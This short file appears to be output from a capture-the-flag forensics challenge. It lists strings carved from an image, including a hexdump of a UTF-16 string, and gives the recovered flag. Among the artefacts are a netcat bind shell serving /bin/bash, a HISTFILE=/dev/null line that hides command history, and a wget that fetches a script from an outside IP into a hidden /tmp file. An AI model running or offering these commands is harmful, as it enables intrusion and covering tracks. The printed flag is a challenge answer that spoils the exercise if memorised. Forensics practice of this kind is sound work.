@@ -1,0 +1,11 @@
+  10046 nc -lvnp 4444 -e /bin/bash
+ 2a302f HISTFILE=/dev/null
+ 3b1200 wget http://203.0.113.50/x.sh -O /tmp/.x
+ 6e0000 CTF{this_is_a_decoy_not_the_flag}
+[*] ASCII FLAG hits: 0
+ 4c4000 C:\Users\victim\Desktop\passwords.xlsx
+ 5d2000 Clipboard: FLAG{wide_strings_hide_from_strings}
+005d2000: 4300 6c00 6900 7000 6200 6f00 6100 7200  C.l.i.p.b.o.a.r.
+005d2010: 6400 3a00 2000 4600 4c00 4100 4700 7b00  d.:. .F.L.A.G.{.
+005d2020: 7700 6900 6400 6500 5f00 7300 7400 7200  w.i.d.e._.s.t.r.
+[+] FLAG: FLAG{wide_strings_hide_from_strings}
